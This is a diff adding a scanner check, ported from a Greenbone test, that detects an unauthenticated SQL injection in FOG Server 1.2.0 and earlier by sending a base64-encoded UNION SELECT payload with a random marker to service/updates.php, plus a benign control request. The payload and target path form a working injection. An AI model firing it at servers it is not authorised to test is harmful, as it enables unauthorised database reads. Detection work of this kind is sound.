@@ -1,0 +1,92 @@
+# FOG Server <= 1.2.0 — SQL injection in service/updates.php (no CVE)
+#
+# updates.php takes a base64-encoded "file" parameter and uses it unescaped in an SQL query, so a
+# UNION SELECT appended to it returns attacker-chosen values in the reply.
+#
+# Detection (QoD 75, category sqli):
+#   GET /fog/service/updates.php?action=ask&file=base64("' UNION ALL SELECT NULL,NULL,0x<hex of random marker>,NULL,NULL-- ")
+#   (the default /fog install path). The reply must contain the random marker the database computed
+#   from the hex literal; the request itself only carries the hex form, so a server that echoes the request
+#   is not reported. Control: the same request with a benign file name must not return the marker.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_fog_server_multi_vuln.nasl (GPL-2.0-only).
+uid: d04c799d-6204-4470-a9ff-bc7966397f56
+name: "FOG Server updates.php SQL injection"
+description: |
+  The service/updates.php script of FOG Server 1.2.0 and earlier builds an SQL query from the base64-encoded
+  "file" parameter without escaping it, which allows an unauthenticated attacker to read the database.
+
+  The test sends a UNION SELECT whose third column is the hexadecimal form of a random marker and reports the
+  server when the marker comes back in the reply. A request with a benign file name is sent as a control.
+  Nothing is written on the target.
+cves: []
+severity: critical
+category: sqli
+confidence_base: 0.30
+tags: [fog, fog-server, sqli, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let m = "noctis" + rand_hex(6);
+      let sql = "' UNION ALL SELECT NULL,NULL,0x" + hexstr(m) + ",NULL,NULL-- ";
+      let e1 = str_replace(str_replace(str_replace(base64_encode(sql), "+", "%2B"), "/", "%2F"), "=", "%3D");
+      let e2 = str_replace(str_replace(str_replace(base64_encode("noctis-benign-" + rand_hex(4)), "+", "%2B"), "/", "%2F"), "=", "%3D");
+      #{ m: m, b64: e1, ctl: e2 }
+    store_as: g
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {status: 0, body: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {status: 0, body: ""}
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/fog/service/updates.php?action=ask&file={{g.b64}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: r
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/fog/service/updates.php?action=ask&file={{g.ctl}}"
+    condition: "r.status == 200 && r.body.contains(g.m)"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      #{ hit: r.status == 200 && r.body.contains(g.m) && c.status > 0 && !c.body.contains(g.m) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "FOG Server updates.php SQL injection"
+        description: "service/updates.php returned a random marker that the database computed from an injected UNION SELECT, while a request with a benign file name did not return it."
+        remediation: "Upgrade FOG Server to a release newer than 1.2.0 and do not expose its web interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "UNION SELECT marker {{g.m}} returned by /fog/service/updates.php"
+      stop: true
